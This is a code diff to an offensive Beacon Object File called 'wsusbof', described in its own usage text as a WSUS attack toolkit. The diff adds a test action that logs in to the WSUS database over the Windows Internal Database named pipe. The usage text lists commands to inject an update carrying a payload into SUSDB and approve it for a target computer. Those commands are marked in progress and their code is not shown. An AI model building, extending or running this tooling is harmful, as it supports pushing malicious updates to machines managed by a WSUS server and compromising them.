@@ -12,6 +12,9 @@
 #include <windows.h>
 #include "beacon.h"
 
+/* single translation unit: the TDS stack is compiled in with the BOF */
+#include "../tds/tds.c"
+
 /* ---------------- DFR ---------------- */
 DECLSPEC_IMPORT LONG   WINAPI ADVAPI32$RegOpenKeyExA(HKEY, LPCSTR, DWORD, REGSAM, PHKEY);
 DECLSPEC_IMPORT LONG   WINAPI ADVAPI32$RegQueryValueExA(HKEY, LPCSTR, LPDWORD, LPDWORD, LPBYTE, LPDWORD);
@@ -25,14 +28,7 @@ DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$HeapFree(HANDLE, DWORD, LPVOID);
 #define HFREE(p)   KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, (p))
 
 /* ---------------- tiny string helpers (no CRT) ---------------- */
-static unsigned int xstrlen(const char *s)
-{
-    unsigned int n = 0;
-    if (!s) return 0;
-    while (s[n]) n++;
-    return n;
-}
-
+/* xstrlen/xmemcpy/xmalloc/xfree come from the inlined TDS stack (tds.c) */
 static int xstreq(const char *a, const char *b)
 {
     if (!a || !b) return 0;
@@ -58,6 +54,7 @@ static void usage(void)
 {
     BeaconPrintf(CALLBACK_OUTPUT, "wsusbof — WSUS attack toolkit (BOF)");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof locate                                 : dump WSUS server + WU client config of this host");
+    BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof test [pipe] [db]                       : TDS handshake + SELECT @@VERSION over the WID pipe");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof create <title> <author> <kb> <payload>  : inject update into SUSDB   [TDS, in progress]");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof approve <updateid> <computer>         : approve update for target   [TDS, in progress]");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof check                                  : list injected updates       [TDS, in progress]");
@@ -208,6 +205,74 @@ static void action_locate(void)
     BeaconPrintf(CALLBACK_OUTPUT, "=== locate complete ===");
 }
 
+/* ---------------- test (TDS smoke) ----------------
+ * wsusbof test [pipe-name] [database]
+ * Opens the WID named pipe, runs the full TDS handshake (PRELOGIN +
+ * LOGIN7/SSPI + batch) and prints SELECT @@VERSION. This is the wire-level
+ * verification entry point — run it on the WSUS host itself.
+ */
+static unsigned short *a2u_alloc(const char *s)
+{
+    unsigned int n = xstrlen(s), i;
+    unsigned short *w = (unsigned short *)xmalloc((size_t)(n + 1) * 2);
+    if (!w) return NULL;
+    for (i = 0; i < n; i++) w[i] = (unsigned short)s[i];
+    w[n] = 0;
+    return w;
+}
+
+static void print_result_messages(tds_result *r)
+{
+    tds_msg *m;
+    for (m = r->errors; m; m = m->next)
+        BeaconPrintf(CALLBACK_ERROR, "[!] SQL error %ld sev %d: %s", m->msgno, m->severity, m->text);
+    for (m = r->infos; m; m = m->next)
+        BeaconPrintf(CALLBACK_OUTPUT, "[i] %s", m->text);
+}
+
+static void action_test(datap *parser)
+{
+    char *pipe = BeaconDataExtract(parser, NULL);
+    char *db   = BeaconDataExtract(parser, NULL);
+    tds_conn *c = NULL;
+    tds_result *r = NULL;
+    unsigned short *sql = NULL;
+    int rc, i;
+
+    if (!pipe || !*pipe) pipe = "\\\\.\\pipe\\MICROSOFT##WID\\tsql\\query";
+    if (!db || !*db)     db   = "SUSDB";
+
+    BeaconPrintf(CALLBACK_OUTPUT, "[*] wsusbof test: pipe=%s db=%s", pipe, db);
+
+    rc = tds_connect_pipe(pipe, db, &c);
+    if (rc != TDS_OK) {
+        BeaconPrintf(CALLBACK_ERROR, "[!] connect/handshake failed (%d): %s", rc, tds_last_error(c));
+        tds_close(c);
+        return;
+    }
+    BeaconPrintf(CALLBACK_OUTPUT, "[+] TDS login OK (PRELOGIN + SSPI + LOGINACK)");
+
+    sql = a2u_alloc("SELECT @@VERSION");
+    if (!sql) { BeaconPrintf(CALLBACK_ERROR, "[!] oom"); tds_close(c); return; }
+
+    rc = tds_sqlbatch(c, sql, &r);
+    xfree(sql);
+    if (r) {
+        print_result_messages(r);
+        for (i = 0; i < 16; i++)
+            if (r->cells[i]) BeaconPrintf(CALLBACK_OUTPUT, "[+] %s", r->cells[i]);
+        tds_result_free(r);
+    }
+    if (rc != TDS_OK) {
+        if (rc != TDS_ERR_SQLERROR)
+            BeaconPrintf(CALLBACK_ERROR, "[!] batch failed (%d): %s", rc, tds_last_error(c));
+        tds_close(c);
+        return;
+    }
+    BeaconPrintf(CALLBACK_OUTPUT, "[+] batch OK — TDS stack verified against live WID");
+    tds_close(c);
+}
+
 /* ---------------- entrypoint ---------------- */
 void go(char *args, int alen)
 {
@@ -236,6 +301,8 @@ void go(char *args, int alen)
 
     if (xstreq(action, "locate")) {
         action_locate();
+    } else if (xstreq(action, "test")) {
+        action_test(&parser);
     } else if (xstreq(action, "create") ||
                xstreq(action, "approve") ||
                xstreq(action, "check") ||
